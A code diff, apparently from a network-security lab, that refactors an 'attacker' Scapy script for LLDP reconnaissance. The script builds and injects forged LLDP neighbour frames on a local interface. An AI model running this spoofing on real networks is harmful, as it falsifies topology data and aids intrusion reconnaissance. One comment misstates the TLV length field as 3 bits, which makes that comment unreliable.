@@ -8,17 +8,26 @@ Futtatás (Windows): emelt PowerShellben
   & .\.venv\Scripts\python.exe attacker\lldp_recon.py "Ethernet" [--inject]
 """
 import sys
-from scapy.all import sniff, Ether, sendp, conf
+from scapy.all import Ether, sendp, conf
 
-from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
+from _common import (pick_iface, mac_of, ensure_utf8_stdout,
+                     ensure_privileges, sniff_for)
 
 LLDP_DST, LLDP_ETHTYPE = "01:80:c2:00:00:0e", 0x88CC
 
+
+def tlv(tlv_type, payload):
+    """LLDP TLV fejléc: 7 bit típus + 3 bit hossz, 16 bitben csomagolva."""
+    if len(payload) > 511:
+        raise ValueError("Túl hosszú LLDP TLV payload")
+    return ((tlv_type << 9) | len(payload)).to_bytes(2, "big") + payload
+
+
 def build_fake_lldp(our_mac):
-    chassis = b"\x02\x07\x04" + bytes.fromhex(our_mac.replace(":", ""))
-    port = b"\x04\x05\x03\x00\x12\x46\x61\x30\x2f\x38"
-    ttl = b"\x06\x02\x00\x78"
-    return chassis + port + ttl + b"\x00"
+    chassis = tlv(1, b"\x04" + bytes.fromhex(our_mac.replace(":", "")))
+    port = tlv(2, b"\x03" + b"Fa0/8")       # subtype 3 = interface name
+    ttl = tlv(3, b"\x00\x78")               # 120 másodperc
+    return chassis + port + ttl + tlv(0, b"")  # End-of-LLDPDU: 00 00
 
 def show_lldp(pkt):
     print(f"[+] LLDPDU látva: {pkt[Ether].src}, {len(pkt)} bájt")
@@ -37,8 +46,9 @@ def main():
         for _ in range(5):
             sendp(frame, verbose=0, iface=iface)
     print(f"[*] LLDP-figyelés a(z) {iface}-n 30 mp-ig...")
-    sniff(iface=iface, lfilter=lambda p: Ether in p and p[Ether].type == LLDP_ETHTYPE,
-          prn=show_lldp, store=0, timeout=30)
+    sniff_for(30, iface=iface,
+              lfilter=lambda p: Ether in p and p[Ether].type == LLDP_ETHTYPE,
+              prn=show_lldp)
 
 if __name__ == "__main__":
     main()
